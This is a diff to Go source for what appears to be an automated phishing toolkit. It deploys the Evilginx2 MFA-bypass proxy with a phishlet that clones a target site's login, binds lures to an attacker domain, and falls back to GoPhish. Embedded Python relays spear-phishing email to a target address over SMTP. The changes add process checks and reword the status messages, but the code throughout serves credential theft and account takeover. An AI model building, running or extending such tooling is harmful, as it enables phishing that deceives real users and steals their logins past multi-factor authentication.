@@ -253,12 +253,16 @@ PID=$(pgrep -f 'evilginx' | head -1)
 if [ -n "$PID" ]; then echo "[+] Evilginx2 running (pid $PID)"; else echo "[!] Evilginx2 did not stay up — see /var/log/evilginx2.log"; fi
 curl -sk -o /dev/null -m 3 https://127.0.0.1/ 2>/dev/null && echo "[+] Port 443 accepting connections" || echo "[i] Port 443 not yet bound — operator should bind it interactively"`, shellQuote(bin))
 
-	if _, err := sb.Execute(ctx, runCmd); err != nil {
+	runOut, err := sb.Execute(ctx, runCmd)
+	if err != nil {
 		return "", fmt.Errorf("failed to start evilginx2: %v", err)
+	}
+	if !strings.Contains(runOut, "Evilginx2 running") {
+		return "", fmt.Errorf("evilginx2 did not stay running:\n%s", runOut)
 	}
 
 	return fmt.Sprintf(
-		"[+] Evilginx2 MFA-bypass framework deployed in sandbox.\n[+] Binary: %s\n[+] Phishlet: %s (clones %s login)\n[+] Attacker domain: %s\n\nOperator console to bind the lure:\n  evilginx\n  phishlets hostname %s %s\n  phishlets get lure %s http://%s/login\n\n[!] Point a DNS A record for %s at the sandbox IP; terminate TLS on 443 for the signed cert.",
+		"[+] Evilginx2 process is running in the sandbox (not yet serving a lure).\n[+] Binary: %s\n[+] Phishlet: %s (clones %s login)\n[+] Attacker domain: %s\n\nOperator console to bind the lure:\n  evilginx\n  phishlets hostname %s %s\n  phishlets get lure %s http://%s/login\n\n[!] Point a DNS A record for %s at the sandbox IP; terminate TLS on 443 for the signed cert.\n[!] MFA bypass is NOT verified until a real login is captured.",
 		bin, site, targetSite, domainName, site, domainName, site, domainName, domainName,
 	), nil
 }
@@ -272,10 +276,12 @@ func deployGoPhish(ctx context.Context, domainName, targetSite string, sb *sandb
 	fi
 	cd /opt/gophish
 	nohup ./gophish > /var/log/gophish.log 2>&1 &
-	sleep 3`
+	sleep 3
+	pgrep -f '/opt/gophish/gophish' > /dev/null || { echo "GOPHISH_NOT_RUNNING"; tail -20 /var/log/gophish.log; exit 1; }`
 
-	if _, err := sb.Execute(ctx, dlCmd); err != nil {
-		return "", fmt.Errorf("failed to deploy GoPhish: %v", err)
+	dlOut, err := sb.Execute(ctx, dlCmd)
+	if err != nil {
+		return "", fmt.Errorf("failed to deploy GoPhish: %v\nOutput: %s", err, dlOut)
 	}
 
 	extractCmd := `grep 'Please login with the username admin and the password' /var/log/gophish.log | awk '{print $NF}' | tr -d '"'`
@@ -284,7 +290,7 @@ func deployGoPhish(ctx context.Context, domainName, targetSite string, sb *sandb
 		return "", fmt.Errorf("failed to retrieve GoPhish credentials: %v", err)
 	}
 
-	return fmt.Sprintf("[!] Evilginx2 install unavailable — fell back to GoPhish (campaign management, no MFA bypass).\n[+] GoPhish deployed in sandbox on port 3333.\n[!] Admin Credentials: admin / %s\n[!] Configure the %s campaign via the REST API or Web UI.", strings.TrimSpace(pass), targetSite), nil
+	return fmt.Sprintf("[!] Evilginx2 install unavailable — fell back to GoPhish (campaign management, no MFA bypass).\n[+] GoPhish process is running in the sandbox (port 3333 not independently verified).\n[!] Admin Credentials: admin / %s\n[!] Configure the %s campaign via the REST API or Web UI.", strings.TrimSpace(pass), targetSite), nil
 }
 
 // GeneratePhishEmail creates a highly tailored HTML spear-phishing template.
@@ -391,15 +397,19 @@ try:
         server.starttls()
     server.sendmail(SENDER_EMAIL, TARGET_EMAIL, msg.as_string())
     server.quit()
-    print("Email sent successfully!")
+    print("EMAIL_SENT_OK")
 except Exception as e:
     print(f"Failed to send email: {e}")
+    raise SystemExit(1)
 PYEOF
 python3 /tmp/send_phish.py`, smtpServer, senderEmail, targetEmail)
 
 	out, err := sb.Execute(ctx, pyScript)
 	if err != nil {
-		return "", fmt.Errorf("failed to execute phishing script: %w\nOutput: %s", err, out)
+		return "", fmt.Errorf("failed to relay phishing email: %w\nOutput: %s", err, out)
+	}
+	if !strings.Contains(out, "EMAIL_SENT_OK") {
+		return "", fmt.Errorf("SMTP relay did not confirm delivery:\n%s", out)
 	}
 
 	return fmt.Sprintf("[+] Phishing email relayed via %s to %s.\nOutput: %s", smtpServer, targetEmail, out), nil
